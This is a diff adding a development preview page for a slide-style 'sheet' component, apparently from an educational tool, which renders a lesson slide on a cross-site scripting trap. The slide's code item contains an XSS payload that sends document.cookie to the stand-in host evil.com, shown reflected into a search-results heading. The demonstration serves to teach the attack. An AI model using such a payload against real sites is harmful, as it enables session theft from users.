@@ -1,0 +1,23 @@
+<!doctype html>
+<html lang="en">
+  <head><meta charset="UTF-8" /><title>Maven sheet preview</title><style>html { background: #7d8799 !important; }</style></head>
+  <body>
+    <div id="root"></div>
+    <script>window.__noAutoLesson = true; window.__noAutoTalk = true;</script>
+    <script type="module">
+      import "/src/dev/mock.ts";
+      import "/src/board/sheet-main.tsx";
+      setTimeout(() => {
+        const emit = window.__mavenEmitEvent;
+        emit("sheet:open", { to: "sheet-0", title: "1 · The trap", color: "red" });
+        emit("sheet:add", { to: "sheet-0", items: [
+          { type: "icon", id: "atk", icon: "venetian-mask", text: "evil.com", color: "red" },
+          { type: "icon", id: "you", icon: "laptop", text: "your browser", color: "blue" },
+          { type: "arrow", from: "atk", to: "you", text: "hidden form" },
+          { type: "code", id: "c1", lang: "html", text: "?q=<script>fetch('https://evil.com/?c='+document.cookie)<\/script>\n<h2>Results for: <script>fetch('https://evil.com/?c='+document.cookie)<\/script></h2>", highlight: [2], label: "the search text becomes live code" },
+        ] });
+        emit("sheet:open", { to: "sheet-9", title: "not me" });
+      }, 500);
+    </script>
+  </body>
+</html>
